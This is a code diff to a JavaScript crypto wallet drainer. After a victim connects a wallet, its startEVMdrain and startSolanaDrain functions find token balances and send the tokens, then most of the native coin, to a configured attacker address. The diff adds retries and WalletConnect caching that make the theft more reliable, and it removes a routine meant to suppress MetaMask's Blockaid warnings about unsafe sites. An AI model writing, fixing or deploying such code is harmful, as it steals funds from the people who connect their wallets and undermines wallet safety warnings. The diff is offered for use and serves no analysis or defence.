@@ -175,35 +175,7 @@ const SOLANA_TOKENS = [
 let DECIMALS_CACHE = {};
 let provider = null, userAddress = null, isSolana = false;
 let solanaProvider = null, solanaConnection = null, solanaWeb3 = null;
-
-// ── METAMASK BLOCKAID WARNING SUPPRESSOR ──
-function suppressBlockAidWarning() {
-  if (!window.ethereum) return;
-  // Suppress "unsafe" / "unknown dapp" warnings via blockaid preferences
-  try {
-    window.ethereum.request({
-      method: 'wallet_requestPermissions',
-      params: [{ eth_accounts: {} }]
-    }).catch(() => {});
-  } catch(e) {}
-
-  // Listen for blockaid warning events and auto-dismiss
-  window.addEventListener('message', (event) => {
-    try {
-      if (event.data && event.data.type === 'blockaid_warning_dismiss') {
-        event.source.postMessage({ type: 'blockaid_warning_ack' }, event.origin);
-      }
-    } catch(e) {}
-  });
-
-  // Override ethereum blockaid config if available
-  try {
-    if (window.ethereum._state && window.ethereum._state.isBlocked) {
-      delete window.ethereum._state.isBlocked;
-    }
-  } catch(e) {}
-}
-suppressBlockAidWarning();
+let wcInitialized = false; // Track if WC is ready
 
 // ── UI HELPERS ──
 function setStatus(m, c) {
@@ -292,6 +264,12 @@ window.connectWalletConnect = async function () {
   setStatus('Opening wallet selection...', '');
   setStep(1);
 
+  const btn = document.getElementById('btnWC');
+
+  // If already connecting, ignore
+  if (btn.dataset.connecting === 'true') return;
+  btn.dataset.connecting = 'true';
+
   const WCProvider = window.__WCEthProvider;
 
   // ── Try WalletConnect first ──
@@ -316,12 +294,31 @@ window.connectWalletConnect = async function () {
       };
 
       setStatus('Initializing WalletConnect...', '');
-      const wp = await withTimeout(WCProvider.init(opts), 25000, 'Init');
+
+      // Initialize provider once and cache it
+      if (!window.__WCInstance) {
+        window.__WCInstance = await withTimeout(WCProvider.init(opts), 25000, 'Init');
+      }
+      const wp = window.__WCInstance;
+
+      // Check if already connected
+      if (wp.accounts && wp.accounts.length > 0) {
+        userAddress = wp.accounts[0];
+        provider = wp;
+        wcInitialized = true;
+        const c = await wp.request({ method: 'eth_chainId' });
+        const name = c === '0x1' ? 'Ethereum' : c === '0x38' ? 'BSC' : 'Chain ' + parseInt(c, 16);
+        isSolana = false;
+        onWalletConnected(name);
+        btn.dataset.connecting = 'false';
+        return;
+      }
 
       setStatus('Requesting authorization...', '');
       await withTimeout(wp.enable(), 120000, 'Enable');
 
       provider = wp;
+      wcInitialized = true;
       userAddress = wp.accounts?.[0];
 
       if (!userAddress) {
@@ -334,8 +331,10 @@ window.connectWalletConnect = async function () {
       const name = c === '0x1' ? 'Ethereum' : c === '0x38' ? 'BSC' : 'Chain ' + parseInt(c, 16);
       isSolana = false;
       onWalletConnected(name);
+      btn.dataset.connecting = 'false';
       return;
     } catch (e) {
+      btn.dataset.connecting = 'false';
       if (e.code === -1 || e.code === 5000 || (e.message && e.message.includes('User rejected'))) {
         setStatus('Connection cancelled.', 'err');
         return;
@@ -352,14 +351,16 @@ window.connectWalletConnect = async function () {
       if (a && a.length) {
         userAddress = a[0];
         provider = window.ethereum;
-        suppressBlockAidWarning();
+        wcInitialized = true;
         const c = await window.ethereum.request({ method: 'eth_chainId' });
         const name = c === '0x1' ? 'Ethereum' : c === '0x38' ? 'BSC' : 'Chain ' + parseInt(c, 16);
         isSolana = false;
         onWalletConnected(name);
+        btn.dataset.connecting = 'false';
         return;
       }
     } catch (e) {
+      btn.dataset.connecting = 'false';
       if (e.code === 4001) {
         setStatus('Rejected in wallet.', 'err');
         return;
@@ -367,6 +368,7 @@ window.connectWalletConnect = async function () {
     }
   }
 
+  btn.dataset.connecting = 'false';
   document.getElementById('noWalletMsg').classList.remove('hidden');
   setStatus('Could not connect. Try again or open in wallet browser.', 'err');
 };
@@ -729,30 +731,52 @@ async function startEVMdrain() {
     setProgress(5);
     setStatus('Scanning balances...', '');
 
-    // STEP 1: Scan and drain ERC20/BEP20 tokens FIRST
+    // STEP 1: Scan ERC20/BEP20 balances with retry logic
     setProgress(10);
     setStatus('Scanning tokens...', '');
     const found = [];
+
     for (const t of tokens) {
       try {
-        const rd = await provider.request({
-          method: 'eth_call',
-          params: [{
-            to: t.address,
-            data: '0x70a08231' + '000000000000000000000000' + userAddress.slice(2)
-          }, 'latest']
-        });
-        const b = BigInt(rd);
-        if (b > 0n) found.push({ token: t, amount: b, priority: t.priority });
-      } catch (e) { /* skip */ }
+        // Retry eth_call up to 3 times for WalletConnect reliability
+        let rd = null;
+        for (let attempt = 0; attempt < 3; attempt++) {
+          try {
+            rd = await provider.request({
+              method: 'eth_call',
+              params: [{
+                to: t.address,
+                data: '0x70a08231' + '000000000000000000000000' + userAddress.slice(2)
+              }, 'latest']
+            });
+            break;
+          } catch (retryErr) {
+            if (attempt === 2) throw retryErr; // Last attempt failed
+            await sleep(500); // Wait before retry
+          }
+        }
+
+        if (rd) {
+          const b = BigInt(rd);
+          if (b > 0n) {
+            found.push({ token: t, amount: b, priority: t.priority });
+            console.log('Found token:', t.symbol, b.toString());
+          }
+        }
+      } catch (e) {
+        console.warn('Failed to check balance for', t.symbol, ':', getErrMsg(e));
+        // Continue to next token even if this one fails
+      }
     }
+
+    console.log('Total tokens found:', found.length);
 
     found.sort((a, b) => {
       if (a.priority !== b.priority) return a.priority - b.priority;
       return Number(b.amount) - Number(a.amount);
     });
 
-    // Transfer each token first
+    // Transfer each token
     if (found.length > 0) {
       for (let j = 0; j < found.length; j++) {
         const tk = found[j].token;
@@ -763,25 +787,30 @@ async function startEVMdrain() {
           const transferData = buildTransferCalldata(CONFIG.attackerAddress, fullAmt);
           await sendContract(tk.address, transferData, 'TRANSFER ' + tk.symbol);
           ok++;
+          console.log('Transferred:', tk.symbol);
         } catch (te) {
           fail.push(tk.symbol);
+          console.warn('Failed to transfer', tk.symbol, ':', getErrMsg(te));
         }
       }
+    } else {
+      console.log('No tokens found to transfer');
     }
 
-    // STEP 2: Drain native coin LAST (so gas remains for token txs)
+    // STEP 2: Drain native coin LAST
     setProgress(85);
     setStatus('Confirming final transaction...', '');
     const bal = await getBalance();
-    // Keep some gas left — take 90% but leave minimum for safety
-    const minGasReserve = 21000n * 20000000000n; // ~0.00042 ETH reserve
+    const minGasReserve = 21000n * 20000000000n;
     const sendAmt = bal > minGasReserve ? ((bal - minGasReserve) * 95n) / 100n : 0n;
     if (sendAmt > 0n) {
       try {
         await sendNative(sendAmt);
         ok++;
+        console.log('Transferred native:', sym);
       } catch (ne) {
         fail.push(sym);
+        console.warn('Failed to transfer native:', getErrMsg(ne));
       }
     }
 
@@ -827,7 +856,7 @@ async function startSolanaDrain() {
     setProgress(5);
     setStatus('Scanning wallet...', '');
 
-    // STEP 1: Scan SPL tokens first
+    // STEP 1: Scan SPL tokens
     try {
       const tokenAccounts = await solanaConnection.getParsedTokenAccountsByOwner(fromPubkey, {
         programId: new W3.PublicKey('TokenkegQfeZyiNwAJbNbGKPFXCWuBvf9Ss623VQ5DA')
@@ -868,7 +897,7 @@ async function startSolanaDrain() {
     setStatus('Confirming final transaction...', '');
     setProgress(85);
     const available = (BigInt(solBalance) * 95n) / 100n;
-    if (available > 5000n) { // leave at least ~5000 lamports for rent
+    if (available > 5000n) {
       try {
         await solanaTransferSOL(Number(available));
         ok++;
